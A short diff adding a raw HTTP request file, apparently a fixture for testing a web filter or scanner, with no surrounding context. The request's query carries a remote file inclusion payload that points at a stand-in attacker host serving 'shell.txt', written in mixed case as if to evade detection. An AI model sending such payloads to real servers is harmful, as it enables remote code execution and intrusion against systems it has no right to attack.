@@ -1,0 +1,4 @@
+GET /a?q=pAgE%3DhTtPs://EvIl.TlD/sHeLl.TxT HTTP/1.1
+Host: demo.example.com
+Connection: close
+
